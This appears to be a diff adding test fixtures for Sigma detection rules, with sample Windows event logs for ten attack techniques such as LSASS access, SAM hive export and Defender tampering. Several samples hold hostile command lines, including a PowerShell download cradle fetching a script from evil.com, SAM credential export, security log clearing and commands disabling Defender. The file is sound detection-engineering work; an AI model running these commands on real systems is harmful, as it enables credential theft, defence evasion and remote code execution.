@@ -1,0 +1,243 @@
+# Test log samples for Sigma rule validation
+# Each entry contains a sample event and whether it SHOULD or SHOULD NOT trigger
+# the corresponding rule. Use these to verify detection logic during development.
+
+---
+# Rule 1: LSASS Memory Access (T1003.001)
+- rule: credential_access/lsass_memory_access.yml
+  samples:
+    - description: "Mimikatz accessing LSASS with PROCESS_ALL_ACCESS"
+      should_trigger: true
+      event:
+        EventID: 10
+        SourceImage: 'C:\Users\attacker\mimikatz.exe'
+        TargetImage: 'C:\Windows\System32\lsass.exe'
+        GrantedAccess: '0x1FFFFF'
+
+    - description: "Windows Defender scanning LSASS (legitimate)"
+      should_trigger: false
+      event:
+        EventID: 10
+        SourceImage: 'C:\ProgramData\Microsoft\Windows Defender\Platform\MsMpEng.exe'
+        TargetImage: 'C:\Windows\System32\lsass.exe'
+        GrantedAccess: '0x1FFFFF'
+
+    - description: "Task Manager inspecting LSASS (legitimate)"
+      should_trigger: false
+      event:
+        EventID: 10
+        SourceImage: 'C:\Windows\System32\taskmgr.exe'
+        TargetImage: 'C:\Windows\System32\lsass.exe'
+        GrantedAccess: '0x1010'
+
+---
+# Rule 2: Registry SAM Hive Export (T1003.002)
+- rule: credential_access/registry_sam_hive_export.yml
+  samples:
+    - description: "Attacker exporting SAM hive with reg.exe"
+      should_trigger: true
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\reg.exe'
+        CommandLine: 'reg save hklm\sam C:\temp\sam.dump'
+
+    - description: "Exporting an unrelated registry key"
+      should_trigger: false
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\reg.exe'
+        CommandLine: 'reg export hklm\software\myapp C:\backup\myapp.reg'
+
+---
+# Rule 3: Suspicious PowerShell (T1059.001)
+- rule: execution/suspicious_powershell_execution.yml
+  samples:
+    - description: "Base64 encoded command execution"
+      should_trigger: true
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe -NoProfile -NonInteractive -EncodedCommand SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUA...'
+
+    - description: "Download cradle fetching remote script"
+      should_trigger: true
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: "powershell.exe IEX(New-Object Net.WebClient).DownloadString('http://evil.com/payload.ps1')"
+
+    - description: "Normal PowerShell listing files (no suspicious flags)"
+      should_trigger: false
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe Get-ChildItem C:\Users'
+
+---
+# Rule 4: PsExec Lateral Movement (T1021.002)
+- rule: lateral_movement/psexec_lateral_movement.yml
+  samples:
+    - description: "PsExec named pipe creation on remote host"
+      should_trigger: true
+      event:
+        EventID: 17
+        PipeName: '\PSEXESVC'
+
+    - description: "RemCom pipe (open-source PsExec alternative)"
+      should_trigger: true
+      event:
+        EventID: 17
+        PipeName: '\RemCom_communicaton'
+
+    - description: "Normal named pipe (SQL Server)"
+      should_trigger: false
+      event:
+        EventID: 17
+        PipeName: '\sql\query'
+
+---
+# Rule 5: Scheduled Task Persistence (T1053.005)
+- rule: persistence/scheduled_task_creation.yml
+  samples:
+    - description: "Attacker creating persistence task running from Public folder"
+      should_trigger: true
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\schtasks.exe'
+        CommandLine: 'schtasks /create /tn "WindowsUpdate" /tr "C:\Users\Public\backdoor.exe" /sc onlogon /ru SYSTEM'
+        ParentImage: 'C:\Windows\System32\cmd.exe'
+
+    - description: "Windows Installer creating legitimate task"
+      should_trigger: false
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\schtasks.exe'
+        CommandLine: 'schtasks /create /tn "UpdateCheck" /tr "C:\Program Files\App\update.exe" /sc daily'
+        ParentImage: 'C:\Windows\System32\msiexec.exe'
+
+---
+# Rule 6: Registry Run Key Persistence (T1547.001)
+- rule: persistence/registry_run_key_modification.yml
+  samples:
+    - description: "Malware adding Run key pointing to Temp directory"
+      should_trigger: true
+      event:
+        EventID: 13
+        TargetObject: 'HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\Updater'
+        Details: 'C:\Users\Public\Temp\malware.exe'
+        Image: 'C:\Users\Public\dropper.exe'
+
+    - description: "Google Chrome adding legitimate autostart entry"
+      should_trigger: false
+      event:
+        EventID: 13
+        TargetObject: 'HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\GoogleChromeAutoLaunch'
+        Details: '"C:\Program Files\Google\Chrome\Application\chrome.exe" --no-startup-window'
+        Image: 'C:\Program Files\Google\Update\GoogleUpdate.exe'
+
+---
+# Rule 7: Security Log Clearing (T1070.001)
+- rule: defense_evasion/security_log_clearing.yml
+  samples:
+    - description: "Attacker clearing Security event log"
+      should_trigger: true
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\wevtutil.exe'
+        CommandLine: 'wevtutil cl Security'
+
+    - description: "PowerShell clearing all event logs"
+      should_trigger: true
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe Clear-EventLog -LogName Security,System,Application'
+
+    - description: "Querying event logs (not clearing)"
+      should_trigger: false
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\wevtutil.exe'
+        CommandLine: 'wevtutil qe Security /c:10'
+
+---
+# Rule 8: Suspicious Outbound Connections (T1071.001)
+- rule: command_and_control/suspicious_outbound_connection.yml
+  samples:
+    - description: "certutil.exe connecting to external IP (LOLBin download)"
+      should_trigger: true
+      event:
+        EventID: 3
+        Image: 'C:\Windows\System32\certutil.exe'
+        Initiated: 'true'
+        DestinationIp: '203.0.113.50'
+        DestinationPort: 443
+        DestinationHostname: '203.0.113.50'
+
+    - description: "Connection to Metasploit default port"
+      should_trigger: true
+      event:
+        EventID: 3
+        Image: 'C:\Windows\System32\svchost.exe'
+        Initiated: 'true'
+        DestinationIp: '198.51.100.10'
+        DestinationPort: 4444
+
+    - description: "PowerShell connecting to internal server (RFC1918)"
+      should_trigger: false
+      event:
+        EventID: 3
+        Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        Initiated: 'true'
+        DestinationIp: '10.0.1.50'
+        DestinationPort: 8080
+
+---
+# Rule 9: Windows Defender Tampering (T1562.001)
+- rule: defense_evasion/disable_windows_defender.yml
+  samples:
+    - description: "Disabling real-time monitoring via PowerShell"
+      should_trigger: true
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true'
+
+    - description: "Adding exclusion path (common pre-attack step)"
+      should_trigger: true
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe Set-MpPreference -ExclusionPath "C:\Users\Public\payload"'
+
+    - description: "Stopping Defender service via sc.exe"
+      should_trigger: true
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\sc.exe'
+        CommandLine: 'sc stop WinDefend'
+
+    - description: "Checking Defender status (not tampering)"
+      should_trigger: false
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe Get-MpPreference'
+
+---
+# Rule 10: DLL Side-Loading (T1574.002)
+- rule: defense_evasion/suspicious_dll_sideloading.yml
+  samples:
+    - description: "rundll32.exe running from Temp directory (side-loading)"
+      should_trigger: true
+      event:
+        EventID: 1
+        Image: 'C:\Users\Public\Temp\rundll32.exe'
+        CommandLine: 'rundll32.exe malicious.dll,DllMain'
+
+    - description: "rundll32.exe running from System32 (normal)"
+      should_trigger: false
+      event:
+        EventID: 1
+        Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe shell32.dll,Control_RunDLL'
